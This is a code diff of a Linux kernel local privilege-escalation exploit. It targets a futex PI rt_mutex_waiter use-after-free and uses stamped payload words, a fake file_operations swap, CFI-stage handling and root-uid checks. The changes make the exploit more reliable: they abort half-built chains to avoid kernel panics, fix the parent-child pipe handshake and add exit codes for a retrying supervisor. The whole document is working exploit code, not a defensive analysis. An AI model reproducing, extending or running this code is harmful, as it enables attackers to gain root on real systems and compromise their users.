@@ -10,41 +10,21 @@
  * waiter (the QEMU TCG panic class is gone by construction).
  */
 
-uint32_t f_wait;
-uint32_t f_pi_target;
-uint32_t f_pi_chain;
-atomic_int waiter_ready;
-atomic_int waiter_waiting;
-atomic_int owner_started;
-atomic_int owner_chain_done;
-atomic_int route_done;
-atomic_int waiter_tid;
-atomic_int punch_consume_go;
-atomic_int punch_consume_stop;
-atomic_int consumer_calls;
-atomic_int consumer_success;
-atomic_int main_route_delay_usec;
 atomic_int pipe_prepare_request;
 atomic_int pipe_prepare_done;
 atomic_int fake_fops_request;
 atomic_int fake_fops_done;
 int memfd_leak;
+/* Set when the stamp/trigger never completed.  Surfaced as exit code 2 so the
+ * supervisor stops retrying in this boot: a half-built PI chain is exactly the
+ * state where a fresh attempt can panic inside rt_mutex_adjust_prio_chain. */
+int stamp_stage_failed;
+extern int cfi_restore_failed; /* fops.c */
 
-/* Payload word indices — correspond to the stale rt_mutex_waiter fields,
- * stamped at buffer+0x58 by the exp64 child (see src/exp64/stack.c). */
-#define EXP_BUF_NWORDS 16
-enum {
-  EXP_W_TREE_PC      = 0,   /* tree_entry.__rb_parent_color (parent, RED) */
-  EXP_W_TREE_RIGHT   = 1,   /* tree_entry.rb_right */
-  EXP_W_TREE_LEFT    = 2,   /* tree_entry.rb_left  = WRITE TARGET */
-  EXP_W_PI_TREE_PC      = 3,
-  EXP_W_PI_TREE_RIGHT   = 4,
-  EXP_W_PI_TREE_LEFT    = 5,
-  EXP_W_TASK         = 6,   /* waiter->task */
-  EXP_W_LOCK         = 7,   /* waiter->lock */
-  EXP_W_PI_PRIO      = 8,
-  EXP_W_PI_DEADLINE  = 9,
-};
+/* Payload word indices live in exp64/payload.h: the orchestrator fills the
+ * buffer at word k, and exp64/stack.c copies word k onto waiter+8*k. */
+#include "exp64/payload.h"
+#define EXP_BUF_NWORDS EXP_BUFFER_WORDS
 
 static void build_exp_buffer_fops(uint64_t *buf) {
   memset(buf, 0, EXP_BUF_NWORDS * sizeof(uint64_t));
@@ -137,7 +117,15 @@ void run_main_route_threads(void) {
       page_base = prepare_good_kernel_page(PAGE_PAYLOAD_exp64);
       reset_main_route_state();
       pr_info("replace_fake_fops this may cause deadlock\n");
-      doreplacefops();
+      if (!doreplacefops()) {
+        /* The stamp/trigger never completed: the fake-fops swap was not
+         * installed, so running the CFI stage would only fail (and touch
+         * kernel state) with a dead stamp child.  Abort the whole attempt
+         * instead of burning a retry on a known-bad chain. */
+        pr_warning("stamp/trigger failed; aborting attempt before CFI\n");
+        stamp_stage_failed = 1;
+        atomic_store(&exploit_abort, 1);
+      }
       atomic_store(&fake_fops_done, 1);
       if (getenv("STOP_AFTER_STAMP")) {
         /* Bisect gate: stop right after the rb-write trigger, before the CFI
@@ -201,7 +189,7 @@ int run_exploit(int argc, char **argv) {
     if (pipe(pp) == 0) {
       pid_t c = fork();
       if (c == 0) {
-        close(pp[0]);
+        /* pp[1] = request to parent, pp[0] = ack back. */
         char *m = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
                        MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
         if (m != MAP_FAILED) {
@@ -210,12 +198,13 @@ int run_exploit(int argc, char **argv) {
         uint64_t info[2] = {(uint64_t)(uintptr_t)m, (uint64_t)getpid()};
         ssize_t w0 = write(pp[1], info, sizeof(info));
         (void)w0;
+        close(pp[1]);
         char sink;
-        ssize_t r = read(pp[1], &sink, 1);
+        ssize_t r = read(pp[0], &sink, 1);
         (void)r;
+        close(pp[0]);
         _exit(0);
       }
-      close(pp[1]);
       uint64_t info[2] = {0, 0};
       ssize_t g = read(pp[0], info, sizeof(info));
       char out[64];
@@ -237,8 +226,9 @@ int run_exploit(int argc, char **argv) {
         pr_info("vmreadv: proc-mem open_errno=%d read=%zd errno=%d data=\"%.24s\"\n",
                 e_open, n, e_read, out);
       }
-      ssize_t w = write(pp[0], "x", 1);
+      ssize_t w = write(pp[1], "x", 1);
       (void)w;
+      close(pp[1]);
       close(pp[0]);
       int st = 0;
       waitpid(c, &st, 0);
@@ -272,14 +262,23 @@ int run_exploit(int argc, char **argv) {
              physrw_read_ok, physrw_write_ok, physrw_read64_ok, physrw_write64_ok,
              root_uid_before, root_uid_after);
   if (pipe_prepare_child > 0) {
-    SYSCHK(kill(pipe_prepare_child, SIGKILL));
-    SYSCHK(waitpid(pipe_prepare_child, NULL, 0));
+    /* Best-effort reap: the child may already be gone (ESRCH) or reaped by
+     * its own path, and SYSCHK here would abort a successful attempt. */
+    kill(pipe_prepare_child, SIGKILL);
+    while (waitpid(pipe_prepare_child, NULL, 0) < 0 && errno == EINTR) {
+    }
   }
   int exploit_ok = atomic_load(&cfi_stage_done) && root_child_done;
   if (exploit_ok) {
     pid_t keeper = spawn_allocation_keeper();
     pr_success("stability keeper pid=%d retaining reclaimed kernel pages\n",
                keeper);
+  }
+  if (stamp_stage_failed) {
+    return 2;
+  }
+  if (cfi_restore_failed) {
+    return 3;
   }
   return exploit_ok ? 0 : 1;
 }
